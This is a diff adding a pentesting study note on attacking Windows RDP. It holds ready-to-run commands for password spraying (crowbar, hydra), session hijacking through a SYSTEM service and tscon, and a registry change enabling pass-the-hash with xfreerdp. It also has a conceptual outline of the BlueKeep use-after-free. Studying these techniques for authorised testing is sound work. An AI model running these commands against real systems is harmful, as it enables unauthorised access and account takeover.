@@ -1,0 +1,87 @@
+---
+id: 44f9bc17-35c3-4d08-abef-8f4d90316746
+created: 2026-07-01T17:34:12
+---
+
+# TOC
+- [[#Attacking RDP|Attacking RDP]]
+  - [[#Misconfigurations|Misconfigurations]]
+    - [[#Spraying|Spraying]]
+  - [[#Protocol Specific Attacks|Protocol Specific Attacks]]
+    - [[#RDP Session Hijacking|RDP Session Hijacking]]
+  - [[#RDP PtH|RDP PtH]]
+- [[#RDP Vuln (BlueKeep)|RDP Vuln (BlueKeep)]]
+  - [[#Concept of Attack|Concept of Attack]]
+    - [[#Init of Attack|Init of Attack]]
+    - [[#Trigger RCE|Trigger RCE]]
+
+# Attacking RDP
+- `TCP/3389`
+
+## Misconfigurations
+
+### Spraying
+
+#### Crowbar
+- `crowbar -b rdp -s 192.168.220.142/32 -U users.txt -c 'password123'`
+
+#### Hydra
+- `hydra -L usernames.txt -p 'password123' <ip> rdp`
+
+## Protocol Specific Attacks
+
+### RDP Session Hijacking
+- to impersonate user w/out password -> `SYSTEM` privileges + MS `tscon.exe` (enables users to connect to another desktop session)
+- `tscon #{TARGET_SESSION_ID} /dest:#{OUR_SESSION_NAME}`
+- local admin priv -> `SYSTEM` priv (**PsExec**, **Mimikatz**)
+- create **Windows service** to run as `Local System`, will exec any binary with `SYSTEM` using `sc.ece`
+  - `sc.exe create sessionhijack binpath = "cmd.exe /k tscon <user_id> /dest:rdp-tcp#13"`
+  - `net start sessionhijack`
+
+## RDP PtH
+- `Restricted Admin Mode` must be enabled
+  - `reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f`
+- `xfreerdp /v:<ip> /u:<user> /pth:<NTLM_HASH>`
+
+
+# RDP Vuln (BlueKeep)
+- RDP `TCP/3389` -> **RCE** ([CVE-2019-0708](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2019-0708))
+- Doesn't require prior access to system
+
+
+## Concept of Attack
+- Based on manipulated requests sent to targeted srv
+- Doesn't require user auth, vuln occurs after initialising connection when basic settings changed b/w client & server
+- `Use-After-Free` (`UAF`): Uses freed mem to exec arbitrary code
+- After fn() is exploited & mem freed, data written to kernel -> allows to overwrite kernel mem
+- used to write instr into freed mem & let CPU exec them
+- [Technicalities](https://unit42.paloaltonetworks.com/exploitation-of-windows-cve-2019-0708-bluekeep-three-ways-to-write-data-into-the-kernel-with-rdp-pdu/)
+
+### Init of Attack
+
+##### 1. Source
+- source is init req of settings exchange b/w server & client that the attacker has manipulated
+
+##### 2. Process
+- req leads to fn used to create virtual channel containing vuln
+
+##### 3. Privileges
+- srv suitable for administering of system.
+- automatically run w `LocalSystem Account` privileges of system
+
+##### 4. Destination
+- Manipulation of fn() redirects to kernel proc
+
+### Trigger RCE
+
+##### 1. Source
+- payload created by attacker that is inserted into process to free memory in kernel to place instr
+
+##### 2. Process
+- process in kernel is triggered to free kernel mem & let CPU point to our code
+
+##### 3. Privileges
+- instr put into freed kernel mem executed w `LocalSystem Account` priv
+
+##### 4. Destination
+- revshell sent over network to our host
